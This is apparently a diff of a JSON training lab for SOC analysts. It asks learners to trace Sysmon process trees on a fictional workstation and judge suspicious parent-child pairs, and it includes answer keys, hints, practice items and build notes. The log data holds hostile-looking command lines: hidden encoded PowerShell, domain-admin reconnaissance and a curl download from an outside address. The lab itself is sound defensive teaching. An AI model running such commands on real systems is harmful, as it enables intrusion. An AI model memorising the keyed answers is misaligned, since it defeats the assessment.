+       "x": "First write down the upward chain you found on the last step.\nThen collect downward: rows whose Parent PID is 6612, then rows whose Parent PID is one of those, until nothing new turns up.\nGo through the options and tick each one whose PID is in your set. Leave the rest."
+      },
+      {
+       "k": "check",
+       "x": "Every right tick earns a share of the points and every wrong tick cancels a right one. The step counts as right only when your ticks match the lineage exactly, so tick on the parent links and nothing else."
+      }
+     ],
+     "try": {
+      "kind": "multi",
+      "q": "Practise on another workstation. Tick every process on the lineage of PID 4150: its ancestors, itself and everything below it. Itself is not listed.",
+      "data": {
+       "type": "log",
+       "title": "Sysmon EID 1, ESSG-WS-0502 (5 rows)",
+       "lines": [
+        "PID 4100 teams.exe parent 3900",
+        "PID 4150 helper.exe parent 4100",
+        "PID 4222 node.exe parent 4150",
+        "PID 4260 updater.exe parent 4100",
+        "PID 4290 crashpad.exe parent 4260"
+       ]
+      },
+      "opt": [
+       "crashpad.exe (4290)",
+       "teams.exe (4100)",
+       "updater.exe (4260)",
+       "node.exe (4222)"
+      ],
+      "key": [
+       1,
+       3
+      ],
+      "yes": "Going up from 4150, its parent is 4100. Going down, 4222 lists 4150 as its parent. The updater at 4260 hangs off 4100, so it and the rows below it are another branch.",
+      "no": "Follow Parent PID upward from the row for 4150, then scan for rows whose Parent PID is 4150. Tick only PIDs that are in that set."
+     }
+    }
+   },
+   {
+    "n": 4,
+    "kind": "multi",
+    "t": "Tick every process whose parent breaks the ancestry table in the reading.",
+    "pts": 36,
+    "data": [
+     {
+      "type": "text",
+      "title": "How to read the extract",
+      "md": "Each row is one process being created. **Parent PID** is the PID of another row; a parent that is not in the extract (such as 492 or 3120) started before it. The user on this workstation is m.fahad. m.fahad is a standard user with no admin rights: the account can write to its own profile under `C:\\Users\\m.fahad`, but not to `C:\\Program Files` or `C:\\Windows\\System32`. Use the ancestry table in the reading as your list of expected and suspicious pairs."
+     },
+     {
+      "type": "table",
+      "title": "Sysmon EID 1, ESSG-WS-0214, 02:00-02:20 UTC (18 of about 200 events)",
+      "h": [
+       "UtcTime",
+       "PID",
+       "Image",
+       "Parent PID",
+       "CommandLine"
+      ],
+      "r": [
+       [
+        "02:00:06",
+        "640",
+        "C:\\Windows\\System32\\services.exe",
+        "492",
+        "services.exe"
+       ],
+       [
+        "02:00:09",
+        "912",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k DcomLaunch -p"
+       ],
+       [
+        "02:00:10",
+        "1044",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k netsvcs -p"
+       ],
+       [
+        "02:00:31",
+        "2760",
+        "C:\\Windows\\System32\\taskhostw.exe",
+        "1044",
+        "taskhostw.exe"
+       ],
+       [
+        "02:00:48",
+        "5120",
+        "C:\\Windows\\System32\\spoolsv.exe",
+        "640",
+        "spoolsv.exe"
+       ],
+       [
+        "02:11:32",
+        "3188",
+        "C:\\Windows\\explorer.exe",
+        "3120",
+        "C:\\Windows\\Explorer.EXE"
+       ],
+       [
+        "02:11:39",
+        "3920",
+        "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+        "3188",
+        "\"chrome.exe\""
+       ],
+       [
+        "02:11:47",
+        "4180",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" \"Q3-Reconciliation.docm\""
+       ],
+       [
+        "02:12:03",
+        "6612",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "4180",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:08",
+        "7040",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "6612",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:41",
+        "7312",
+        "C:\\Users\\m.fahad\\AppData\\Local\\Temp\\svchost.exe",
+        "4180",
+        "svchost.exe"
+       ],
+       [
+        "02:13:20",
+        "7544",
+        "C:\\Windows\\System32\\whoami.exe",
+        "7040",
+        "whoami /all"
+       ],
+       [
+        "02:13:26",
+        "7580",
+        "C:\\Windows\\System32\\net.exe",
+        "7040",
+        "net group \"Domain Admins\" /domain"
+       ],
+       [
+        "02:14:02",
+        "7650",
+        "C:\\Windows\\System32\\cmd.exe",
+        "7312",
+        "cmd.exe /c dir C:\\Shares"
+       ],
+       [
+        "02:16:12",
+        "8964",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" /n \"C:\\Shared\\Templates\\Monthly-Report.dotm\""
+       ],
+       [
+        "02:16:30",
+        "9120",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "8964",
+        "powershell.exe -File \"C:\\Program Files\\EssgTemplates\\sync-templates.ps1\" -Quiet"
+       ],
+       [
+        "02:18:05",
+        "9288",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k UnistackSvcGroup"
+       ],
+       [
+        "02:19:40",
+        "9410",
+        "C:\\Windows\\System32\\notepad.exe",
+        "3188",
+        "notepad.exe"
+       ]
+      ]
+     }
+    ],
+    "opt": [
+     "PID 6612 powershell.exe",
+     "PID 7312 svchost.exe",
+     "PID 9120 powershell.exe",
+     "PID 7040 powershell.exe",
+     "PID 7544 whoami.exe",
+     "PID 3920 chrome.exe",
+     "PID 1044 svchost.exe",
+     "PID 2760 taskhostw.exe"
+    ],
+    "ans": [
+     0,
+     1,
+     2
+    ],
+    "why": "6612 and 9120 are PowerShell started by Word (parents 4180 and 8964), and 7312 is an svchost.exe whose parent is Word rather than services.exe. The service hosts at 912, 1044 and 9288 correctly come from services.exe, chrome.exe comes from explorer.exe and taskhostw.exe from an svchost.exe; PowerShell starting PowerShell, whoami.exe and net.exe are not on the table.",
+    "o": "Done when: you have ticked every process whose parent and child pair is on the suspicious side of the ancestry table, and no pair the table leaves out.",
+    "help": {
+     "why": "A parent that should never start a given child is one of the cheapest strong signals there is. Finding all of them, not only the first, sets the scope.",
+     "h1": "Judge pairs, not names. For each option you need its parent's image, not only its own.",
+     "h3": "For each option, look up the Parent PID and note the parent's image. You now have a parent and child pair. Compare the pair with both columns of the ancestry table. Tick it only if the table lists that pair, or that kind of pair, as suspicious. A pair the table does not mention is not a breach of the table."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the Normal and Suspicious columns of the ancestry table"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "which list to use as your reference"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the Parent PID, then the Image of that parent row"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this when sweeping a host's process events for parent and child pairs that should not exist, so that every one is found and not only the pair the alert named.",
+     "job": "Tick every process whose parent breaks the reading's ancestry table, and no pair the table leaves out.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will check eight processes against the ancestry table in the reading and tick each one whose parent and child pair the table calls suspicious.\nAt the end you have the full list of table breaches on this workstation."
+      },
+      {
+       "k": "where",
+       "x": "In the table under `Processes and ancestry`, the left column lists pairs that are expected and the right column pairs that are not.\nRead each right-hand line closely.",
+       "on": "reading:Concepts"
+      },
+      {
+       "k": "where",
+       "x": "In the Sysmon table, an option gives you the child.\nIts `Parent PID` takes you to the parent's row, and the end of that row's `Image` path is the parent's program name.",
+       "on": "data:1"
+      },
+      {
+       "k": "example",
+       "x": "Invented: PID 800 is rundll32.exe and its parent row is backup-agent.exe.\nWrite it as parent then child: backup-agent.exe, then rundll32.exe. Reversed, it would be a different pair.\nDirection matters when you compare a pair with the table."
+      },
+      {
+       "k": "you",
+       "x": "Take the options in order. For each: find its row, follow Parent PID to the parent's row, and write the pair down as parent then child.\nCompare the written pair with the right-hand column. Tick only on a match."
+      },
+      {
+       "k": "check",
+       "x": "A wrong tick cancels a right one, and a missed breach costs its share. The step counts as right only when your ticks match exactly."
+      }
+     ],
+     "try": {
+      "kind": "multi",
+      "q": "Practise on another workstation. Tick every process whose parent and child pair is on the suspicious side of the reading's ancestry table.",
+      "data": {
+       "type": "log",
+       "title": "Sysmon EID 1, ESSG-DB-0033 (5 rows)",
+       "lines": [
+        "PID 3010 explorer.exe parent 2990",
+        "PID 3150 cmd.exe parent 3010",
+        "PID 3120 sqlservr.exe parent 700",
+        "PID 3188 cmd.exe parent 3120",
+        "PID 3240 ipconfig.exe parent 3188"
+       ]
+      },
+      "opt": [
+       "PID 3240 ipconfig.exe",
+       "PID 3150 cmd.exe",
+       "PID 3010 explorer.exe",
+       "PID 3188 cmd.exe"
+      ],
+      "key": [
+       3
+      ],
+      "yes": "A database engine starting a shell (sqlservr.exe, then cmd.exe) is on the table's suspicious side. The other cmd.exe comes from explorer.exe, which the table does not list, and neither do the explorer.exe and ipconfig.exe rows.",
+      "no": "Write each pair as parent then child and compare it with both columns of the table. Tick only the pairs on the suspicious side."
+     }
+    }
+   },
+   {
+    "n": 5,
+    "kind": "pick",
+    "t": "Judge the process with PID 9120: plausibly benign or clearly suspicious, and on what grounds?",
+    "pts": 10,
+    "data": [
+     {
+      "type": "text",
+      "title": "How to read the extract",
+      "md": "Each row is one process being created. **Parent PID** is the PID of another row; a parent that is not in the extract (such as 492 or 3120) started before it. The user on this workstation is m.fahad. m.fahad is a standard user with no admin rights: the account can write to its own profile under `C:\\Users\\m.fahad`, but not to `C:\\Program Files` or `C:\\Windows\\System32`. Use the ancestry table in the reading as your list of expected and suspicious pairs."
+     },
+     {
+      "type": "table",
+      "title": "Sysmon EID 1, ESSG-WS-0214, 02:00-02:20 UTC (18 of about 200 events)",
+      "h": [
+       "UtcTime",
+       "PID",
+       "Image",
+       "Parent PID",
+       "CommandLine"
+      ],
+      "r": [
+       [
+        "02:00:06",
+        "640",
+        "C:\\Windows\\System32\\services.exe",
+        "492",
+        "services.exe"
+       ],
+       [
+        "02:00:09",
+        "912",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k DcomLaunch -p"
+       ],
+       [
+        "02:00:10",
+        "1044",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k netsvcs -p"
+       ],
+       [
+        "02:00:31",
+        "2760",
+        "C:\\Windows\\System32\\taskhostw.exe",
+        "1044",
+        "taskhostw.exe"
+       ],
+       [
+        "02:00:48",
+        "5120",
+        "C:\\Windows\\System32\\spoolsv.exe",
+        "640",
+        "spoolsv.exe"
+       ],
+       [
+        "02:11:32",
+        "3188",
+        "C:\\Windows\\explorer.exe",
+        "3120",
+        "C:\\Windows\\Explorer.EXE"
+       ],
+       [
+        "02:11:39",
+        "3920",
+        "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+        "3188",
+        "\"chrome.exe\""
+       ],
+       [
+        "02:11:47",
+        "4180",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" \"Q3-Reconciliation.docm\""
+       ],
+       [
+        "02:12:03",
+        "6612",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "4180",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:08",
+        "7040",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "6612",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:41",
+        "7312",
+        "C:\\Users\\m.fahad\\AppData\\Local\\Temp\\svchost.exe",
+        "4180",
+        "svchost.exe"
+       ],
+       [
+        "02:13:20",
+        "7544",
+        "C:\\Windows\\System32\\whoami.exe",
+        "7040",
+        "whoami /all"
+       ],
+       [
+        "02:13:26",
+        "7580",
+        "C:\\Windows\\System32\\net.exe",
+        "7040",
+        "net group \"Domain Admins\" /domain"
+       ],
+       [
+        "02:14:02",
+        "7650",
+        "C:\\Windows\\System32\\cmd.exe",
+        "7312",
+        "cmd.exe /c dir C:\\Shares"
+       ],
+       [
+        "02:16:12",
+        "8964",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" /n \"C:\\Shared\\Templates\\Monthly-Report.dotm\""
+       ],
+       [
+        "02:16:30",
+        "9120",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "8964",
+        "powershell.exe -File \"C:\\Program Files\\EssgTemplates\\sync-templates.ps1\" -Quiet"
+       ],
+       [
+        "02:18:05",
+        "9288",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k UnistackSvcGroup"
+       ],
+       [
+        "02:19:40",
+        "9410",
+        "C:\\Windows\\System32\\notepad.exe",
+        "3188",
+        "notepad.exe"
+       ]
+      ]
+     }
+    ],
+    "opt": [
+     "Clearly suspicious: Word starting PowerShell is on the suspicious side of the table, and the pair alone settles it, so escalate now",
+     "Plausibly benign so far: a named script under Program Files, no hidden window and no encoding, but keep it open until it is read",
+     "Clearly suspicious: it started four minutes after the hidden PowerShell on this host, so it is part of that attack; keep it open",
+     "Plausibly benign: powershell.exe is Microsoft's own program and its image is in System32, so there is nothing more to check here"
+    ],
+    "ans": 1,
+    "why": "The pair is on the table, which is why it was ticked on the last step, but the table only flags; context judges. This command line runs a named script under C:\\Program Files, a folder the note says m.fahad's account cannot write to, with no hidden window and no encoding, and its parent Word was opened on a macro-enabled template from a shared folder. That reads as a template-sync add-in: plausibly benign so far. This host already ran a hostile chain a few minutes earlier, so the safe call is to keep it open until the script is read. The pair alone does not settle it, because presence is not guilt. Timing alone does not either: its parent 8964 hangs off explorer.exe, not off the hidden PowerShell. And 'Microsoft's program in System32' is just as true of PID 6612, so it clears nothing. It would turn suspicious if the script sat in a Temp folder or the line used -enc or -w hidden.",
+    "o": "Done when: you have judged PID 9120 on its parent, path, command line and timing, and chosen the option those facts support.",
+    "help": {
+     "why": "The same parent and child pair can be an attack or an add-in. Context decides, and an analyst who flags every pair alike buries the real one.",
+     "h1": "Compare this row with the other row that has the same kind of parent. What differs?",
+     "h3": "Read the full command line of PID 9120: what is run, from which folder, with which switches. Check the note for who can write to that folder. Read what its parent was opened on. Then read the row for PID 6612 the same way. List the differences and weigh them against the chapter's context tests: parent, command line, timing and rarity. Decide what you would still check before closing."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the paragraph on Microsoft's own binaries, and what context means"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "what the user's account can and cannot write to"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the CommandLine of PID 9120, of its parent and of PID 6612"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this when a rule flags a pair that is suspicious on paper and the command line has to say whether this instance is an attack or routine software.",
+     "job": "Choose the verdict and the grounds for PID 9120: plausibly benign or clearly suspicious, and why.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will judge one flagged process, PID 9120, on its context and choose the option whose verdict and grounds both hold.\nAt the end you have a verdict and the grounds for it, each fact traceable to a row."
+      },
+      {
+       "k": "where",
+       "x": "Read the whole row for PID 9120, then the row of its parent, column by column.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "Read the note `How to read the extract` from start to end.\nNote each fact it gives, one sentence at a time.",
+       "on": "data:0"
+      },
+      {
+       "k": "example",
+       "x": "Invented: a row for PID 520, packer.exe, and a row for its parent, PID 410, buildagent.exe.\nWrite one line per row: who started it, and what the row says it was told to do.\nThen ask whether the two lines make sense together."
+      },
+      {
+       "k": "you",
+       "x": "Before you read the options, read the row for PID 9120 and the row of its parent, and say what each tells you.\nThen read the four options and pick the one whose grounds match your notes."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Practise on another workstation. Judge PID 5071: plausibly benign or clearly suspicious, and on what grounds?",
+      "data": {
+       "type": "log",
+       "title": "Sysmon EID 1, ESSG-WS-0777 (5 rows)",
+       "lines": [
+        "PID 5050 explorer.exe",
+        "PID 5071 curl.exe parent 5050",
+        " curl.exe -o a.bin",
+        " http://203.0.113.40/a.bin",
+        "203.0.113.40 is outside ESSG"
+       ]
+      },
+      "opt": [
+       "Plausibly benign: a person started it from explorer.exe, so it is ordinary use by the user at the keyboard",
+       "Clearly suspicious: a person ran a command-line tool by hand, and ordinary staff never do that on a workstation",
+       "Plausibly benign: it ran only once, and one run is too few to call a pattern, so there is nothing to act on",
+       "Clearly suspicious: the command line fetches a file from an address outside the company and saves it to disk"
+      ],
+      "key": 3,
+      "yes": "The command line fetches a file from 203.0.113.40, an address outside the company. That fact from the rows makes it suspicious, not who started it or how often it ran.",
+      "no": "A reason has to be a fact from the rows. Check each option's reason against the rows: is it printed there?"
+     }
+    }
+   },
+   {
+    "n": 6,
+    "kind": "pick",
+    "t": "Judge the process with PID 7312: plausibly benign or clearly suspicious, and why?",
+    "pts": 10,
+    "data": [
+     {
+      "type": "text",
+      "title": "How to read the extract",
+      "md": "Each row is one process being created. **Parent PID** is the PID of another row; a parent that is not in the extract (such as 492 or 3120) started before it. The user on this workstation is m.fahad. m.fahad is a standard user with no admin rights: the account can write to its own profile under `C:\\Users\\m.fahad`, but not to `C:\\Program Files` or `C:\\Windows\\System32`. Use the ancestry table in the reading as your list of expected and suspicious pairs."
+     },
+     {
+      "type": "table",
+      "title": "Sysmon EID 1, ESSG-WS-0214, 02:00-02:20 UTC (18 of about 200 events)",
+      "h": [
+       "UtcTime",
+       "PID",
+       "Image",
+       "Parent PID",
+       "CommandLine"
+      ],
+      "r": [
+       [
+        "02:00:06",
+        "640",
+        "C:\\Windows\\System32\\services.exe",
+        "492",
+        "services.exe"
+       ],
+       [
+        "02:00:09",
+        "912",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k DcomLaunch -p"
+       ],
+       [
+        "02:00:10",
+        "1044",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k netsvcs -p"
+       ],
+       [
+        "02:00:31",
+        "2760",
+        "C:\\Windows\\System32\\taskhostw.exe",
+        "1044",
+        "taskhostw.exe"
+       ],
+       [
+        "02:00:48",
+        "5120",
+        "C:\\Windows\\System32\\spoolsv.exe",
+        "640",
+        "spoolsv.exe"
+       ],
+       [
+        "02:11:32",
+        "3188",
+        "C:\\Windows\\explorer.exe",
+        "3120",
+        "C:\\Windows\\Explorer.EXE"
+       ],
+       [
+        "02:11:39",
+        "3920",
+        "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+        "3188",
+        "\"chrome.exe\""
+       ],
+       [
+        "02:11:47",
+        "4180",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" \"Q3-Reconciliation.docm\""
+       ],
+       [
+        "02:12:03",
+        "6612",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "4180",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:08",
+        "7040",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "6612",
+        "powershell.exe -nop -w hidden -enc SQBFAF..."
+       ],
+       [
+        "02:12:41",
+        "7312",
+        "C:\\Users\\m.fahad\\AppData\\Local\\Temp\\svchost.exe",
+        "4180",
+        "svchost.exe"
+       ],
+       [
+        "02:13:20",
+        "7544",
+        "C:\\Windows\\System32\\whoami.exe",
+        "7040",
+        "whoami /all"
+       ],
+       [
+        "02:13:26",
+        "7580",
+        "C:\\Windows\\System32\\net.exe",
+        "7040",
+        "net group \"Domain Admins\" /domain"
+       ],
+       [
+        "02:14:02",
+        "7650",
+        "C:\\Windows\\System32\\cmd.exe",
+        "7312",
+        "cmd.exe /c dir C:\\Shares"
+       ],
+       [
+        "02:16:12",
+        "8964",
+        "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "3188",
+        "\"WINWORD.EXE\" /n \"C:\\Shared\\Templates\\Monthly-Report.dotm\""
+       ],
+       [
+        "02:16:30",
+        "9120",
+        "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "8964",
+        "powershell.exe -File \"C:\\Program Files\\EssgTemplates\\sync-templates.ps1\" -Quiet"
+       ],
+       [
+        "02:18:05",
+        "9288",
+        "C:\\Windows\\System32\\svchost.exe",
+        "640",
+        "svchost.exe -k UnistackSvcGroup"
+       ],
+       [
+        "02:19:40",
+        "9410",
+        "C:\\Windows\\System32\\notepad.exe",
+        "3188",
+        "notepad.exe"
+       ]
+      ]
+     }
+    ],
+    "opt": [
+     "Plausibly benign: svchost.exe is a standard Windows program and four copies of it are running in this extract",
+     "Clearly suspicious: its parent is winword.exe and its image sits in a user's Temp folder, not in System32",
+     "Clearly suspicious: it started in the minute after the hidden PowerShell, and that timing alone settles it",
+     "Plausibly benign: services.exe (PID 640) was already running, and that is the parent svchost.exe should have"
+    ],
+    "ans": 1,
+    "why": "svchost.exe has one legitimate parent, services.exe, and this one's Parent PID is 4180, winword.exe. Its Image path is C:\\Users\\m.fahad\\AppData\\Local\\Temp\\svchost.exe, a folder the user's own account can write to, while the real copies run from System32. Counting copies judges it by its name, which is the chapter's first failure mode. services.exe running proves nothing: it is not this row's parent. Timing alone does not settle it either, since the genuine copy at 9288 also started after the PowerShell. Parent and path settle it.",
+    "o": "Done when: you have judged PID 7312 and can give the two facts that settle it.",
+    "help": {
+     "why": "Attackers pick familiar names on purpose. The judgement has to rest on facts a name cannot fake.",
+     "h1": "The chapter opens with this very program. What does it say about where it should come from?",
+     "h3": "Find the row for PID 7312. Note its parent's image and its own full Image path. Compare both with the other rows that carry the same program name. Then pick the option whose reason you can point to in a row, not just the option whose conclusion you agree with."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Cold open",
+      "find": "what the chapter says about this program's parent"
+     },
+     {
+      "k": "read",
+      "sec": "Common failure modes",
+      "find": "the first failure: what to judge a process by"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the Image and Parent PID of PID 7312, beside the other rows with that name"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this when a process has a familiar Windows name and someone asks for it to be cleared, and the rows, not the name, have to settle it.",
+     "job": "Choose the verdict and the reason for PID 7312, with every fact traced to a row.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will judge PID 7312 and pick the option whose verdict and reason both stand up against the rows.\nAt the end you can name the facts your verdict rests on."
+      },
+      {
+       "k": "where",
+       "x": "Read the table under `Processes and ancestry` and the paragraph on LOLBins.\nAsk what each says about judging a process.",
+       "on": "reading:Concepts"
+      },
+      {
+       "k": "where",
+       "x": "Read the whole row for PID 7312, every column.\nThen read any other rows you need to judge it.",
+       "on": "data:1"
+      },
+      {
+       "k": "example",
+       "x": "Invented: PID 330, a row for taskhostw.exe.\nYou read that row whole, then the row it names as its parent.\nYou write one line on each, and a last line on whether the two fit together."
+      },
+      {
+       "k": "you",
+       "x": "Read the row for PID 7312, then the row of its parent, and note what each says.\nRead the note above the table in full.\nThen read the options. Reject any whose reason you cannot point to in a row, even if you agree with its verdict."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Practise on another workstation. Judge PID 3392: plausibly benign or clearly suspicious, and why?",
+      "data": {
+       "type": "log",
+       "title": "Sysmon EID 1, ESSG-FS-0120 (5 rows)",
+       "lines": [
+        "Change CHG-4417, backup, 02:00:",
+        "D:\\Shares to D:\\Archive nightly",
+        "PID 3301 taskhostw.exe",
+        "PID 3392 robocopy.exe parent 3301",
+        "02:00:03 D:\\Shares D:\\Archive /E"
+       ]
+      },
+      "opt": [
+       "Plausibly benign: an approved change names this copy job, its two folders and its hour, and the row matches all three",
+       "Clearly suspicious: it reads from the shared folder D:\\Shares, and reading a whole share is what a data thief does",
+       "Plausibly benign: robocopy.exe is a backup tool, so any run of it can be taken as backup work without a record",
+       "Clearly suspicious: a copy job started by a service host and not by a person, and only people should start copies"
+      ],
+      "key": 0,
+      "yes": "The approved change names a nightly copy from D:\\Shares to D:\\Archive at 02:00, and the row copies those two folders at 02:00:03. A record backs every fact, so it is plausibly benign.",
+      "no": "A reason has to be a fact from the rows. Read what the change record says, then check each part against the process row."
+     }
+    }
+   }
+  ]
+ },
+ "written": [
+  "Process extract of 18 events: the lab names a real .evtx of about 200 events that is not supplied; rows written around the chapter's worked-example tree (explorer 3188, winword 4180, powershell 6612 and 7040, same times) on a workstation ESSG-WS-0214 for the Enterprise Shared Services Group tenant.",
+  "Added a rogue svchost.exe (PID 7312, Temp path, parent winword.exe) from the chapter's cold open, a benign-looking Word-to-PowerShell template sync (PIDs 8964 and 9120) so reasoning is not all one-sided, and whoami/net children under 7040 so the tree has leaves.",
+  "The extract has no sqlservr.exe rows, so that line of the ancestry table is never triggered here.",
+  "Task 1 (the tree) became a fill (walking up and down with a time) and a multi; task 2 a multi; task 3 two picks (one benign, one suspicious). The annotated tree is not drawn; no learner drawing is scored.",
+  "Desk build (15 Dec 2026): step 1 changed from read-and-tick to a four-box fill on linking rows (4 points, taken from step 4, now 36; rubric 44/36/20). The note 'How to read the extract' gained one sentence wherever it is shown: m.fahad is a standard user who can write to the profile but not to Program Files or System32. Steps 5 and 6: all four options rewritten to the same shape and length (the keyed answer keeps its position and meaning; 'Cannot judge without hashing the file' and 'only because its name is svchost.exe' replaced by a right-verdict-wrong-reason option and a timing-only option), with the 'why' naming each. Step 2 and step 5 instructions reworded; wider accepted forms on step 2. A 'Show me how' guide on every step.",
+  "Step guide, batch 2 (22 Dec 2026): every step has a job, cards as points and a practice item (how.try) on other material, none of them the step's own question; no question, option, key or points changed. Every practice uses its own Sysmon extract with different hosts, PIDs and tree shapes, and none uses PID 6612 or its parent chain: s1 ESSG-WS-0302 (a service host with three children); s2 ESSG-WS-0411 (a chain from wininit.exe down to conhost.exe); s3 ESSG-WS-0502 (an Outlook, PDF reader, cmd.exe and certutil.exe branch beside a browser; three right ticks of five); s4 ESSG-DB-0007 (mssql.exe starting a shell and a copy of svchost.exe; two right ticks of five); s5 ESSG-WS-0777 (a spreadsheet starting wscript.exe from a public folder, suspicious); s6 ESSG-WS-0888 (rundll32.exe started by control.exe from System32, plausibly benign). Written by the platform; not reviewed by a practising SOC analyst.",
+  "Step guide, batch 2 verifier fixes (22 Dec 2026): guide content only. Cards and practice items rewritten where they hinted a step's answer, a later answer or the task's verdict, or where an example and its practice shared a case; no question, option, key or points changed. Written by the platform; not reviewed by a practising SOC analyst.",
+  "Round 1 fixes after the batch 2 verifier (22 Dec 2026): V0-C03 steps 1, 3, 4, 5 and 6: practices rebuilt on other trees and PIDs (counts of right ticks 2 and 1), cards no longer name parent, folder and command line as the deciding facts, each practice has its own decoys.",
+  "Round 2 fixes after the batch 2 verifier (22 Dec 2026): guide content only. Steps 1 and 2: the examples work other boxes (the later of two rows, the number of links up and a child's time) and share no value with the practices; step 2's practice is a different tree (msiexec.exe to conhost.exe); step 4's practice is built on the explorer.exe to chrome.exe row and other pairs the table does not list; step 5's where card says only to read the note and its practice is a service created from a public folder; steps 5 and 6: the practices' wrong options no longer share a phrase. No question, option, key or points changed.",
+  "Round 3 fixes after the batch 2 verifier (22 Dec 2026): guide content only. Step 1's example asks for a program name and a time; step 2's example counts links; step 6's practice is a fenced block of short lines. No question, option, key or points changed.",
+  "Specialist and verifier fixes (23 Dec 2026): the reading now says which process starts which (smss.exe starts csrss.exe and wininit.exe; wininit.exe starts services.exe) and names SQL Server's process sqlservr.exe, not mssql.exe; the shared template in the extract is now Monthly-Report.dotm, a macro-enabled template, because a .dotx cannot hold macros; step 5's keyed option is the same option, now worded 'plausibly benign so far ... keep it open until the script is read', since the host already ran a hostile chain. Guide only otherwise: practices rebuilt for steps 2 to 6 (step 2 a two-branch tree walked from a leaf; steps 3 and 4 five lines or fewer, and step 4 no longer reuses the step's explorer to chrome pair; step 5 a download from an outside address; step 6 an approved recurring copy job), each with its own decoys; step 5 and 6 cards no longer name the user's write rights or the same-name comparison; step 3's check card no longer says 'looks bad'. No step id, order, kind, points, question, option order or key index changed. Written by the platform; not reviewed by a practising SOC analyst.",
+  "23 Dec 2026, repair round (V0-C03): the reading no longer says 'twelve' event IDs (the table holds more than twelve); the Concepts line and the Recap now say 'these'. Step 5: the four options now have a similar length and one wrong option also says to keep it open; the 'you' card no longer says that two options can share a verdict. No step id, order, kind, key or points changed. Written by the platform; not reviewed by a practising SOC analyst."
+ ]
+}
